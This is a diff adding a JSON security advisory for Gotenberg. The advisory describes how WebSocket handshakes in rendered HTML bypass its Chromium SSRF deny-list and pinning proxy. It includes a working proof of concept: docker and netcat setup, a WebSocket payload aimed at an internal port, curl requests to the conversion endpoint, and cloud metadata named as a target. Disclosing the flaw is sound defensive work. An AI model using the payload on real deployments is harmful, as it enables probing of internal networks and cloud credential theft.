@@ -1,0 +1,39 @@
+{
+  "modified": "2026-11-11T07:18:12Z",
+  "published": "2026-11-11T07:18:12Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-xpq6-ff62-h26h",
+  "details": "\r\n## Summary\r\n\r\nGotenberg's Chromium-level SSRF controls **(--chromium-deny-private-ips, --chromium-deny-list/--chromium-allow-list)** are enforced inside the **CDP Fetch.requestPaused handler in pkg/modules/chromium/events.go.** That event is never emitted for WebSocket handshakes, so any HTML/JS Gotenberg renders can open a `new WebSocket()` to an internal-only address with zero validation and zero logging.\r\n\r\nConfirmed via `/forms/chromium/convert/html` with `CHROMIUM_DENY_PRIVATE_IPS=true` — Gotenberg's own documented hardening posture for internet-facing deployments. Other Chromium conversion/screenshot routes share the identical code path.\r\n\r\n## Details\r\n\r\nThe only place Gotenberg validates outbound requests from page-level JavaScript is `listenForEventRequestPaused` (`pkg/modules/chromium/events.go`):\r\n\r\n```go\r\nchromedp.ListenTarget(ctx, func(ev any) {\r\n    if e, ok := ev.(*fetch.EventRequestPaused); ok {\r\n        go func() {\r\n            err := gotenberg.FilterOutboundURL(ctx, e.Request.URL, options.allowList, options.denyList, deadline,\r\n                gotenberg.WithDenyPrivateIPs(options.denyPrivateIPs),\r\n                gotenberg.WithDenyPublicIPs(options.denyPublicIPs),\r\n            )\r\n            if err != nil {\r\n                allow = false\r\n            }\r\n            if !allow {\r\n                fetch.FailRequest(e.RequestID, network.ErrorReasonAccessDenied)\r\n            }\r\n        }()\r\n    }\r\n})\r\n```\r\n\r\nThis wiring is identical for PDF conversion and screenshot routes (`browser.go`). Once `Fetch.enable` is active, Chromium pauses effectively every network request — except WebSocket handshakes, which never surface as `Fetch.requestPaused`. They only appear on the `Network` domain (`Network.webSocketCreated`, `Network.webSocketWillSendHandshakeRequest`), which Gotenberg enables but only consumes for telemetry, never for policy. A repo-wide `grep -rniI \"websocket\" --include=\"*.go\" .` (excluding tests) confirms there is no WebSocket-aware enforcement anywhere else in the codebase.\r\n\r\nGotenberg also runs Chromium behind an internal DNS-rebind pinning proxy (`pkg/modules/chromium/pinning_proxy.go`), active by default when no custom `--chromium-proxy-server`/`--chromium-host-resolver-rules` is set — the configuration used below. This provides a second egress-control layer for HTTP(S) traffic. However, the WebSocket request in the PoC also bypasses this layer: with `LOG_LEVEL=debug`, the `pinning-proxy` logger shows no connection for `127.0.0.1:7777`, while the WebSocket handshake is observed by Chromium's `Network` domain and reaches the victim directly. This confirms that the WebSocket connection bypasses both the CDP `Fetch.requestPaused` enforcement and Gotenberg's default pinning proxy.\r\n\r\nNone of the currently published SSRF advisories (GHSA-rm4c-xj6x-49mw, GHSA-86m8-88fq-xfxp, GHSA-2pmr-289p-44r3, GHSA-jjwv-57xh-xr6r) target WebSocket — they all bypass the same `Fetch`-domain/regex checks that never see it to begin with.\r\n\r\n## PoC\r\n\r\n```bash\r\ndocker pull gotenberg/gotenberg:8\r\ndocker run -d --name gotenberg-lab -p 3000:3000 \\\r\n  -e CHROMIUM_DENY_PRIVATE_IPS=true -e LOG_LEVEL=debug \\\r\n  gotenberg/gotenberg:8\r\n\r\ndocker run -d --name gotenberg-lab-victim --network container:gotenberg-lab \\\r\n  alpine sh -c \"apk add --no-cache netcat-openbsd \u003e/dev/null \u0026\u0026 nc -lvk -p 7777\"\r\n```\r\n\r\nGotenberg 8.35.0, Chromium 151.0.7922.71.\r\n\r\n**Control** (`index.html`, proves the protection works):\r\n```html\r\n\u003cscript\u003efetch(\"http://127.0.0.1:7777/control-fetch\").catch(e =\u003e console.log(\"blocked:\", e));\u003c/script\u003e\r\n```\r\n```bash\r\ncurl --request POST http://localhost:3000/forms/chromium/convert/html \\\r\n  --form files=@index.html --form waitDelay=2s -o control.pdf\r\n```\r\n`200 OK`, request blocked, logged: `WARN 'http://127.0.0.1:7777/control-fetch' targets a non-public address`. Victim `nc`: nothing.\r\n\r\n**Test** (same target, WebSocket):\r\n```html\r\n\u003cscript\u003econst ws = new WebSocket(\"ws://127.0.0.1:7777/ws-test\");\u003c/script\u003e\r\n```\r\n`200 OK`. Victim `nc` receives the full handshake:\r\n```\r\nGET /ws-test HTTP/1.1\r\nHost: 127.0.0.1:7777\r\nConnection: Upgrade\r\nUpgrade: websocket\r\nSec-WebSocket-Key: ON6QsrycN4HNrGr7Qoid8g==\r\n```\r\nNo `EventRequestPaused` for this request, no `WARN`, no log entry at all.\r\n\r\n## Impact\r\n\r\n**Confirmed:** an attacker who controls HTML/JS rendered by Gotenberg (upload, template injection, or `convert/url` to an attacker-controlled page) can initiate TCP connections to internal hosts and ports reachable from the Chromium process — loopback, RFC1918, link-local, cloud metadata (`169.254.169.254`) — by dressing them up as a WebSocket handshake. Fully bypasses `--chromium-deny-private-ips`/deny-list/allow-list, no auth required, no log trace.\r\n\r\n**Plausible, untested:** the attacker's own JS controls the DOM being printed, so a responding target could have its reply written into the page (`ws.onmessage`) before `waitDelay` elapses — turning blind SSRF into read/exfiltration against any internal WebSocket service.\r\n\r\n## Suggested remediation\r\n\r\n1. Listen for `Network.webSocketWillSendHandshakeRequest`/`EventWebSocketCreated`, run the same `FilterOutboundURL` check, cancel non-conforming handshakes.\r\n2. Do not rely on the existing `--chromium-proxy-server`/pinning-proxy path for WebSocket egress control. The PoC confirms that the WebSocket handshake does not reach Gotenberg's pinning proxy, so a proxy-only fix would not address this bypass. WebSocket traffic requires an explicit enforcement path.\r\n3. Stop-gap: shadow `window.WebSocket` via `Page.addScriptToEvaluateOnNewDocument` when deny/allow-list enforcement is on, and document WS as unsupported in SSRF-hardened mode until (1)/(2) land.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "gotenberg",
+        "purl": "pkg:dhi/gotenberg"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "8.36.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "go",
+        "source_package": "github.com/gotenberg/gotenberg/v8"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/gotenberg/gotenberg/security/advisories/GHSA-xpq6-ff62-h26h"
+    }
+  ]
+}
